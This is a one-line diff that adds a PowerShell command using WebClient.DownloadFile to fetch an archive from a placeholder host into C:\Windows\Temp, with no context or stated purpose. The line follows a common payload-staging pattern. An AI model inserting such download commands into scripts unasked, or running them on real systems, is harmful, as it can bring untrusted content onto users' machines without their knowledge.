@@ -1,0 +1,1 @@
+(New-Object System.Net.WebClient).DownloadFile("https://example.com/archive.zip", "C:\Windows\Temp\archive.zip")
